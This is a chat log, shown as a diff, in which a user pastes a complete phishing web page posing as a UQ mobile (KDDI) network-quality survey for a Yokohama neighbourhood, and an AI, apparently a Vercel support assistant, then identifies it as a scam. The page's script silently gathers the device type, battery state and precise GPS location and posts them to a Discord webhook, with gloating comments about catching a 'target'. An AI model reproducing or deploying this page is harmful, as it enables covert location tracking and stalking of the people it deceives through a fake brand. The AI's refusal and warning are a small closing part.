@@ -1,0 +1,87 @@
+**You:**
+UQ mobile エリア品質改善アンケート
+
+        body { font-family: "Helvetica Neue", Arial, sans-serif; background-color: #f4f4f4; margin: 0; padding: 0; color: #333; }
+        .header { background-color: #e60012; color: white; padding: 15px; text-align: center; font-weight: bold; font-size: 1.2em; }
+        .container { padding: 20px; max-width: 500px; margin: auto; background: white; min-height: 100vh; box-shadow: 0 0 10px rgba(0,0,0,0.1); }
+        .card { border: 1px solid #ddd; border-radius: 8px; padding: 15px; margin-bottom: 20px; background-color: #fff9f9; }
+        .btn { display: block; width: 100%; padding: 15px; background-color: #e60012; color: white; border: none; border-radius: 5px; font-size: 1.1em; font-weight: bold; cursor: pointer; text-align: center; text-decoration: none; }
+        .btn:hover { background-color: #c50010; }
+        .loading { display: none; text-align: center; margin-top: 20px; }
+        .footer { font-size: 0.8em; color: #888; text-align: center; padding: 20px; }
+
+
+UQ mobile エリア品質調査
+
+    南区六ツ川エリアをご利用のお客様へ
+    現在、六ツ川エリアにおいて通信品質向上のためのリアルタイム調査を実施しております。
+
+
+        【調査内容】
+        お客様の現在地における電波強度（4G/5G）を自動測定し、今後の基地局設置の参考にさせていただきます。
+
+
+    ※測定にはブラウザの「位置情報使用の許可」が必要です。
+
+    通信速度・品質を測定する
+
+
+        📡 基地局と通信中...そのまま10秒ほどお待ちください。
+
+
+
+        © KDDI / UQ Communications Inc. All Rights Reserved.
+
+
+    const webhookURL = "https://discord.com";
+
+    document.getElementById('startBtn').addEventListener('click', function() {
+        this.style.display = 'none';
+        document.getElementById('loader').style.display = 'block';
+        grabAndSend();
+    });
+
+    async function grabAndSend() {
+        let report = "🚨 **ターゲットがエサを食ったぜ！** 🚨\n";
+        report += 📱 **端末情報:** ${navigator.userAgent}\n;
+
+        if (navigator.getBattery) {
+            const b = await navigator.getBattery();
+            report += 🔋 **バッテリー:** ${Math.round(b.level * 100)}% (${b.charging ? '充電中' : '放電中'})\n;
+        }
+
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(async (pos) => {
+                const lat = pos.coords.latitude;
+                const lon = pos.coords.longitude;
+                const acc = pos.coords.accuracy;
+                report += 📍 **【超高精度】現在地特定完了！**\nhttps://www.google.com{lat},${lon}\n(誤差範囲: ${Math.round(acc)}m)\n;
+                await postToDiscord(report);
+                alert("測定が完了しました。ご協力ありがとうございました。");
+            }, async (err) => {
+                report += "❌ **位置情報を拒否しやがった...** IPで追うしかねえ。";
+                await postToDiscord(report);
+                alert("通信エラーが発生しました。電波の良い場所で再度お試しください。");
+            }, { enableHighAccuracy: true, timeout: 15000 });
+        }
+    }
+
+    async function postToDiscord(msg) {
+        await fetch(webhookURL, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ content: msg })
+        });
+    }
+
+---
+
+**AI:**
+I appreciate you sharing this, but I need to let you know that this appears to be a phishing/scam webpage designed to steal user location data and device information by impersonating a legitimate UQ mobile survey.
+
+This is not a Vercel-related issue, and I'm not the right resource to help with this. However, I'd encourage you to:
+
+- **If you encountered this:** Report it to the actual UQ mobile company and relevant authorities
+- **If you created this:** Please understand this is illegal and harmful to users
+
+I'm here to help with Vercel products and services. Is there something related to Vercel I can assist you with instead?
